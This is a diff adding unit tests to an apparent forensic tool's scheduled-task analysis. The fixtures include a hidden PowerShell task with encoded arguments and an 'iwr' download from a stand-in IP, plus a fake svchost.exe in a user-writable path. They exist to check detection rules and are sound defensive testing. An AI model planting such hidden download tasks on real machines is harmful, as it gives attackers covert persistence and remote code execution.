@@ -175,6 +175,27 @@ class Windows(_ti.Investigate):
         tl = [e for e in rep["timeline"] if e["kind"] == "win.recycled"]
         self.assertEqual([e["when_utc"][:19] for e in tl], ["2024-06-01T03:04:05"])
 
+    def test_scheduled_tasks(self):
+        ts, rep = self._go(W.task_xml(command="C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", hidden=True, date="2024-06-01T03:04:05Z",
+                                      arguments="-w hidden -enc SQBFAFgA -Password Hunter2pass; iwr http://198.51.100.7/a", uri="\\Updater"))
+        self.assertEqual(ts["e0.classify"]["result"]["result"]["output"]["evidence_type"], "windows_scheduled_task")
+        self.assertEqual(ts["e0.windows"]["state"], "completed")
+        self.assertEqual(sorted(f["rule"] for f in rep["findings"] if f["rule"]), ["task_hidden", "task_script_host_suspicious_args"])
+        sus = next(f for f in rep["findings"] if f["rule"] == "task_script_host_suspicious_args")
+        self.assertEqual(sus["basis"][0]["locator"], "\\Updater action 1")
+        self.assertTrue(all(f["explanation"]["catalogued"] for f in rep["findings"] if f["rule"]))
+        self.assertNotIn("Hunter2pass", repr(rep))
+        self.assertEqual([e["kind"] for e in rep["timeline"] if e["kind"].startswith("win.task")], ["win.task_registered"])
+
+    def test_scheduled_task_user_writable_command(self):
+        _, rep = self._go(W.task_xml(command="%APPDATA%\\Microsoft\\svchost.exe", uri="\\OneDrive Sync"))
+        self.assertEqual([f["rule"] for f in rep["findings"] if f["rule"]], ["task_user_writable_command"])
+        self.assertFalse([e for e in rep["timeline"] if e["kind"] == "win.task_registered"])         # no zone on the date: not placed on the UTC timeline
+
+    def test_scheduled_task_builtin_is_quiet(self):
+        _, rep = self._go(W.task_xml())                                                             # a built-in maintenance task
+        self.assertEqual([f["rule"] for f in rep["findings"] if f["rule"]], [])
+
     def test_mam_compressed_prefetch_is_reported_unsupported_not_guessed(self):
         self.start()
         ev = self.upload(b"MAM\x04" + struct.pack("<I", 4000) + os.urandom(200), "w10.pf")
